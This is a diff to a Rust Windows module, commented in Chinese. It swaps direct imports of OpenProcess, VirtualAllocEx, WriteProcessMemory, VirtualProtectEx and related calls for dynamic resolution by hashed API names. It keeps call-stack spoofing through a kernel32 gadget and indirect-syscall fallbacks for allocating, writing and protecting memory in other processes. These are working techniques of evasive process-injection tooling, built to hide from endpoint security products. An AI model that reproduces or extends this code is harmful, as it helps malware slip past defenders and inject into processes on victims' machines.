@@ -36,27 +36,20 @@ mod imp {
     use std::sync::OnceLock;
 
     use windows_sys::Win32::Foundation::HANDLE;
-    use windows_sys::Win32::System::Diagnostics::Debug::WriteProcessMemory;
     use windows_sys::Win32::System::Memory::{
-        MEM_COMMIT, MEM_RELEASE, MEM_RESERVE, PAGE_READWRITE, VirtualAlloc, VirtualAllocEx,
-        VirtualFree, VirtualProtect, VirtualProtectEx,
+        MEM_COMMIT, MEM_RELEASE, MEM_RESERVE, PAGE_READWRITE,
     };
-    use windows_sys::Win32::System::Threading::OpenProcess;
 
     /// `kernel32.dll` 内 `jmp [rbx]` gadget 的地址；初始化成功后才有值。
     static SPOOF_GADGET: OnceLock<u64> = OnceLock::new();
 
     /// 解析 kernel32 的基址与映像大小，建立调用栈伪造用的 gadget 缓存。
     pub(super) fn init_spoof_gadget() {
+        let Some(base) = crate::dynapi::module_base(crate::dynapi::Module::Kernel32) else {
+            return;
+        };
         // SAFETY: kernel32 是进程常驻模块；仅读取已映射的 PE 头。
         unsafe {
-            let module = windows_sys::Win32::System::LibraryLoader::GetModuleHandleA(
-                c"kernel32.dll".as_ptr().cast(),
-            );
-            if module.is_null() {
-                return;
-            }
-            let base = module as *const u8;
             if *(base as *const u16) != 0x5A4D {
                 return;
             }
@@ -95,7 +88,9 @@ mod imp {
             return base;
         }
         // SAFETY: 参数与 Win32 契约一致；失败返回空指针由调用方处理。
-        unsafe { VirtualAlloc(std::ptr::null(), size, MEM_COMMIT | MEM_RESERVE, protect) }
+        unsafe {
+            crate::dynapi::virtual_alloc(std::ptr::null(), size, MEM_COMMIT | MEM_RESERVE, protect)
+        }
     }
 
     /// 在 `hint` 附近申请内存；优先间接 syscall，失败回落 `VirtualAlloc(hint, ..)`。
@@ -114,7 +109,7 @@ mod imp {
             return base;
         }
         // SAFETY: hint 只是偏好地址，内核可忽略。
-        unsafe { VirtualAlloc(hint, size, MEM_COMMIT | MEM_RESERVE, protect) }
+        unsafe { crate::dynapi::virtual_alloc(hint, size, MEM_COMMIT | MEM_RESERVE, protect) }
     }
 
     /// 释放虚拟内存；优先间接 syscall，失败回落 `VirtualFree(.., MEM_RELEASE)`。
@@ -135,7 +130,7 @@ mod imp {
         }
         // SAFETY: 调用方只释放自己申请过的基址。
         unsafe {
-            VirtualFree(addr, 0, MEM_RELEASE);
+            crate::dynapi::virtual_free(addr, 0, MEM_RELEASE);
         }
     }
 
@@ -156,7 +151,8 @@ mod imp {
         }
         let mut fallback_old: u32 = 0;
         // SAFETY: 参数由调用方按 Win32 契约给出。
-        let ok = unsafe { VirtualProtect(addr, size, new_protect, &mut fallback_old) };
+        let ok =
+            unsafe { crate::dynapi::virtual_protect(addr, size, new_protect, &mut fallback_old) };
         if ok != 0 { Some(fallback_old) } else { None }
     }
 
@@ -177,7 +173,7 @@ mod imp {
         }
         // SAFETY: process 是调用方持有的有效进程句柄。
         unsafe {
-            VirtualAllocEx(
+            crate::dynapi::virtual_alloc_ex(
                 process as HANDLE,
                 std::ptr::null(),
                 size,
@@ -203,7 +199,13 @@ mod imp {
         let mut fallback_written: usize = 0;
         // SAFETY: 参数由调用方按 Win32 契约给出。
         let ok = unsafe {
-            WriteProcessMemory(process as HANDLE, base, buffer, size, &mut fallback_written)
+            crate::dynapi::write_process_memory(
+                process as HANDLE,
+                base,
+                buffer,
+                size,
+                &mut fallback_written,
+            )
         };
         ok != 0
     }
@@ -230,7 +232,7 @@ mod imp {
         }
         let mut fallback_old: u32 = 0;
         let ok = unsafe {
-            VirtualProtectEx(
+            crate::dynapi::virtual_protect_ex(
                 process as HANDLE,
                 addr as *const c_void,
                 size,
@@ -247,19 +249,22 @@ mod imp {
     /// 带调用栈伪造的 `OpenProcess`：返回真实句柄，失败时回落直接调用。
     pub fn open_process(pid: u32, access: u32) -> HANDLE {
         if let Some(&gadget) = SPOOF_GADGET.get() {
-            let target =
-                OpenProcess as unsafe extern "system" fn(u32, i32, u32) -> HANDLE as *const c_void;
-            // SAFETY: OpenProcess 是 extern "system" fn(HANDLE, BOOL, u32)；
-            // 第 4 个参数被调用方忽略。gadget 来自已映射的 kernel32。
-            let handle = unsafe {
-                crate::spoof::spoof_call_4(gadget, target, access as usize, 0, pid as usize, 0)
-            } as HANDLE;
-            if !handle.is_null() {
-                return handle;
+            const OPEN_PROCESS: u64 = crate::strhash::fnv1a64(b"OpenProcess");
+            if let Some(target) =
+                crate::dynapi::export(crate::dynapi::Module::Kernel32, OPEN_PROCESS)
+            {
+                // SAFETY: target 是 OpenProcess 的 extern "system" 函数指针；
+                // 第 4 个参数被调用方忽略。gadget 来自已映射的 kernel32。
+                let handle = unsafe {
+                    crate::spoof::spoof_call_4(gadget, target, access as usize, 0, pid as usize, 0)
+                } as HANDLE;
+                if !handle.is_null() {
+                    return handle;
+                }
             }
         }
         // SAFETY: 与 OpenProcess 的 Win32 契约一致。
-        unsafe { OpenProcess(access, 0, pid) }
+        unsafe { crate::dynapi::open_process(access, 0, pid) }
     }
 }
 
